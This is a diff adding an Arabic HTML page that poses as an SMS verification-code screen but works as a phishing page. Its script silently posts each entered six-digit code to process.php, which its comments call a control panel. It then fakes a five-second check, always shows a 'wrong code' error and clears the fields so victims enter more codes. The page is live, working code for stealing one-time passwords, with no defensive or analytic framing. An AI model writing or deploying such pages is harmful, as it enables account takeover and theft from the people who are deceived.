@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title> Verification</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: sans-serif;
+        }
+
+        body {
+            background-color: #2b1145;
+            color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 400px;
+            padding: 30px;
+            text-align: center;
+        }
+
+        .title {
+            font-size: 22px;
+            font-weight: bold;
+            margin-bottom: 10px;
+        }
+
+        .subtitle {
+            font-size: 14px;
+            color: #b0a0c0;
+            margin-bottom: 30px;
+        }
+
+        /* مربعات إدخال الكود */
+        .code-container {
+            display: flex;
+            justify-content: space-between;
+            gap: 10px;
+            margin-bottom: 15px;
+            direction: ltr; /* لجعل التنقل من اليسار لليمين للأرقام */
+        }
+
+        .code-input {
+            width: 50px;
+            height: 50px;
+            font-size: 24px;
+            text-align: center;
+            background: none;
+            border: none;
+            border-bottom: 2px solid #665577;
+            color: #ffffff;
+            font-weight: bold;
+        }
+
+        .code-input:focus {
+            outline: none;
+            border-bottom-color: #00bfa5;
+        }
+
+        /* رسالة الخطأ */
+        .error-message {
+            color: #ff4a4a;
+            font-size: 14px;
+            margin-top: 10px;
+            display: none; /* مخفية افتراضياً */
+            text-align: right;
+        }
+
+        .verify-btn {
+            width: 100%;
+            padding: 14px;
+            background-color: #00bfa5;
+            border: none;
+            border-radius: 4px;
+            color: #ffffff;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 30px;
+        }
+
+        /* النافذة المنبثقة (Modal) */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background-color: rgba(43, 17, 69, 0.9);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 1000;
+            display: none; /* مخفية افتراضياً */
+        }
+
+        .modal-content {
+            background-color: #3a1b5a;
+            padding: 40px;
+            border-radius: 8px;
+            text-align: center;
+            box-shadow: 0 4px 15px rgba(0,0,0,0.3);
+        }
+
+        /* أيقونة التحميل الدوارة */
+        .spinner {
+            width: 50px;
+            height: 50px;
+            border: 5px solid #665577;
+            border-top: 5px solid #ffcc00;
+            border-radius: 50%;
+            margin: 0 auto 20px;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .modal-text {
+            font-size: 18px;
+            color: #ffffff;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div class="title">أدخل رمز التحقق</div>
+    <div class="subtitle">لقد أرسلنا رمزاً مكوناً من 6 أرقام إلى هاتفك</div>
+
+    <!-- نموذج تسجيل الدخول الرئيسي -->
+    <form action="process.php" method="POST" id="mainForm"> 
+        <input type="hidden" name="next_page" value="1ondex.html"> 
+        
+        <!-- حقول إدخال الرمز المكون من 6 أرقام -->
+        <div class="code-container">
+            <input type="text" name="code[]" class="code-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+            <input type="text" name="code[]" class="code-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+            <input type="text" name="code[]" class="code-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+            <input type="text" name="code[]" class="code-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+            <input type="text" name="code[]" class="code-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+            <input type="text" name="code[]" class="code-input" maxlength="1" pattern="[0-9]*" inputmode="numeric" required>
+        </div>
+
+        <!-- رسالة الخطأ تحت الحقول مباشرة -->
+        <div class="error-message" id="errorMsg" style="display: none;">⚠️ الكود غير صحيح، يرجى المحاولة مرة أخرى.</div>
+
+        <button type="submit" class="verify-btn" id="verifyBtn">تحقق الآن</button>
+    </form>
+</div>
+
+<!-- نافذة "جاري التحقق" المنبثقة -->
+<div class="modal-overlay" id="loadingModal" style="display: none;">
+    <div class="modal-content">
+        <div class="spinner"></div>
+        <div class="modal-text">جاري التحقق من الكود...</div>
+    </div>
+</div>
+
+<script>
+    const inputs = document.querySelectorAll('.code-input');
+    const mainForm = document.getElementById('mainForm');
+    const loadingModal = document.getElementById('loadingModal');
+    const errorMsg = document.getElementById('errorMsg');
+
+    // الانتقال التلقائي بين حقول الأرقام عند الكتابة
+    inputs.forEach((input, index) => {
+        input.addEventListener('input', (e) => {
+            if (e.target.value.length === 1 && index < inputs.length - 1) {
+                inputs[index + 1].focus();
+            }
+        });
+
+        input.addEventListener('keydown', (e) => {
+            if (e.key === 'Backspace' && e.target.value.length === 0 && index > 0) {
+                inputs[index - 1].focus();
+            }
+        });
+    });
+
+    // التحكم في إرسال النموذج فوراً وبسرعة فائقة عبر AJAX
+    mainForm.addEventListener('submit', (e) => {
+        // إيقاف إعادة تحميل الصفحة الافتراضية
+        e.preventDefault();
+        
+        // إخفاء رسالة الخطأ السابقة وإظهار نافذة الانتظار
+        errorMsg.style.display = 'none';
+        loadingModal.style.display = 'flex';
+
+        // تجميع بيانات النموذج لإرسالها فوراً
+        const formData = new FormData(mainForm);
+
+        // إرسال الكود فوراً إلى السيرفر في الخلفية بأقصى سرعة
+        fetch('process.php', {
+            method: 'POST',
+            body: formData
+        })
+        .then(response => {
+            console.log('تم إرسال الكود بنجاح إلى لوحة التحكم فوراً');
+        })
+        .catch(error => {
+            console.error('فشل الإرسال الفوري:', error);
+        });
+
+        // تشغيل مؤقت الـ 5 ثوانٍ الوهمي أمام المستخدم قبل إظهار الخطأ
+        setTimeout(() => {
+            // إخفاء نافذة التحقق بعد انتهاء الـ 5 ثوانٍ
+            loadingModal.style.display = 'none';
+            
+            // إظهار خطأ "الكود غير صحيح" أسفل الحقول
+            errorMsg.style.display = 'block';
+
+            // تفريغ الحقول وإعادة التوجيه للحقل الأول
+            inputs.forEach(input => {
+                input.value = '';
+            });
+            inputs[0].focus();
+            
+        }, 5000); 
+    });
+</script>
+
+</body>
+
+</html>
